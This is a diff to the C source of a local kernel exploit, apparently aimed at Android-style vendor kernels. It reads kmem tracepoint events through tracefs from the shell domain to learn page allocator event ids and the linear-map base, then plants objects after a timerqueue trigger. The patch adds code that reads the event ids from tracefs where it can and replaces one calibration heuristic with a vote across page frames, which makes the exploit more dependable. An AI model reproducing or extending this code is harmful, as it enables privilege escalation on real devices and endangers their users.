@@ -41,7 +41,9 @@
  * The trigger leaves a stale timerqueue node; every failed plant parks
  * without reaping (a reaped uncontrolled node panics this kernel).  Reboot
  * is the only cleanup.  Event ids and the linear-map base are discovered at
- * runtime; the tracefs metadata files are not readable from the shell domain.
+ * runtime; the tracefs metadata files are root-only on most builds, so the
+ * ids are learned from a capture and only cross-checked when the id file can
+ * be read.
  */
 #define _GNU_SOURCE
 #include <stdio.h>
@@ -1096,6 +1098,29 @@ static int rd_file(const char *path, char *buf, size_t cap)
 }
 
 /*
+ * One event's per-boot id, as the kernel writes it into a record's
+ * common_type.  The file is authoritative when it can be read, but tracefs
+ * creates it 0440 root:root; a vendor build that opens tracefs to shell for
+ * `enable`/`trace` does not necessarily open this too.  Failure is therefore
+ * normal and the caller falls back to reading the ids out of a capture.
+ */
+static int event_id(const char *name, unsigned *out)
+{
+    char path[192], val[32], *end;
+    long v;
+
+    snprintf(path, sizeof(path), TR "/events/kmem/%s/id", name);
+    if (rd_file(path, val, sizeof(val)) <= 0)
+        return -1;
+    errno = 0;
+    v = strtol(val, &end, 10);
+    if (errno || end == val || v <= 0 || v > 0xffff)
+        return -1;
+    *out = (unsigned)v;
+    return 0;
+}
+
+/*
  * Enable the three kmem events the exploit reads.
  *
  * The rss_stat trigger is the documented single-write path, but a failed
@@ -1418,12 +1443,16 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
 struct page_pair
 {
     unsigned long long pfn;
-    unsigned alloc_type, free_type, hits;
+    unsigned alloc_type, free_type;
 };
 
 /*
- * Page event ids are assigned at boot and the tracefs metadata is root-only.
- * Allocate/free anonymous pages and pair the same pfn: first alloc, then free.
+ * Page event ids are assigned at boot.  events/kmem/<event>/id states them
+ * outright but is 0440 root:root, so on most builds it cannot be read from
+ * the shell domain; read it when possible and otherwise learn both ids from
+ * a capture.  The capture allocates anonymous pages and frees them again, so
+ * nearly every pfn is seen as alloc-then-free; the id pair that the majority
+ * of pfns agree on is the answer.
  */
 static int discover_page_types(unsigned char *raw)
 {
@@ -1477,7 +1506,6 @@ static int discover_page_types(unsigned char *raw)
                     pairs[k].alloc_type = type;
                 else if (!pairs[k].free_type)
                     pairs[k].free_type = type;
-                pairs[k].hits++;
                 goto next;
             }
         }
@@ -1491,31 +1519,89 @@ static int discover_page_types(unsigned char *raw)
              * and the garbage is reported as page_free -- which leaves
              * scan_reclaim() watching an event that never fires. */
             pairs[np].free_type = 0;
-            pairs[np].hits = 1;
             np++;
         }
     next:;
     }
 
     {
-        struct page_pair *best = NULL;
+        /*
+         * Vote for the (alloc, free) id pair by how many pfns agree, not by
+         * how many records one pfn has.
+         *
+         * The old code took the pair of the single pfn with the most
+         * records.  A pfn can legitimately have three: direct reclaim run in
+         * this task's context during a page fault frees a page cache page
+         * (common_pid is the faulting task), the next fault is handed that
+         * same pfn, and munmap frees it again -- free, alloc, free.  That
+         * pair inverts the two ids, outvotes the ~1024 ordinary two-record
+         * pfns, and leaves `g_t_page_alloc` pointing at mm_page_free.  The
+         * calibration burst is all allocations, so vote_base() then finds
+         * zero page records and prints `best=0 count=0` with a perfectly
+         * good slab geometry and timer_site.  One pfn must not outvote a
+         * thousand: count agreeing pfns instead.
+         */
+        struct id_vote
+        {
+            unsigned a, f;
+            int n;
+        } vote[32];
+        int nv = 0, best = -1;
+        unsigned file_a = 0, file_f = 0;
+        int have_file;
 
         for (int k = 0; k < np; k++)
-            if (pairs[k].alloc_type && pairs[k].free_type &&
-                pairs[k].alloc_type != pairs[k].free_type &&
-                (!best || pairs[k].hits > best->hits))
-                best = &pairs[k];
-        if (!best)
+        {
+            int j;
+
+            if (!pairs[k].alloc_type || !pairs[k].free_type ||
+                pairs[k].alloc_type == pairs[k].free_type)
+                continue;
+            for (j = 0; j < nv; j++)
+                if (vote[j].a == pairs[k].alloc_type &&
+                    vote[j].f == pairs[k].free_type)
+                {
+                    vote[j].n++;
+                    break;
+                }
+            if (j == nv && nv < (int)(sizeof(vote) / sizeof(vote[0])))
+            {
+                vote[nv].a = pairs[k].alloc_type;
+                vote[nv].f = pairs[k].free_type;
+                vote[nv].n = 1;
+                nv++;
+            }
+        }
+        for (int j = 0; j < nv; j++)
+            if (best < 0 || vote[j].n > vote[best].n)
+                best = j;
+
+        have_file = !event_id("mm_page_alloc", &file_a) &&
+                    !event_id("mm_page_free", &file_f) && file_a != file_f;
+        if (best < 0 && !have_file)
         {
             logf("[-] page event ids not found (records=%zu pairs=%d)\n",
                  (size_t)n, np);
             return -1;
         }
-        g_t_page_alloc = best->alloc_type;
-        g_t_page_free = best->free_type;
+        if (best >= 0)
+        {
+            g_t_page_alloc = vote[best].a;
+            g_t_page_free = vote[best].f;
+        }
+        if (have_file)
+        {
+            if (best >= 0 && (file_a != g_t_page_alloc ||
+                              file_f != g_t_page_free))
+                logf("[!] page event ids: capture voted alloc=%u free=%u, "
+                     "tracefs says alloc=%u free=%u; using tracefs\n",
+                     g_t_page_alloc, g_t_page_free, file_a, file_f);
+            g_t_page_alloc = file_a;
+            g_t_page_free = file_f;
+        }
+        logf("[ids] page_alloc=%u page_free=%u pairs=%d\n", g_t_page_alloc,
+             g_t_page_free, np);
     }
-    logf("[ids] page_alloc=%u page_free=%u pairs=%d\n",
-         g_t_page_alloc, g_t_page_free, np);
     return 0;
 }
 
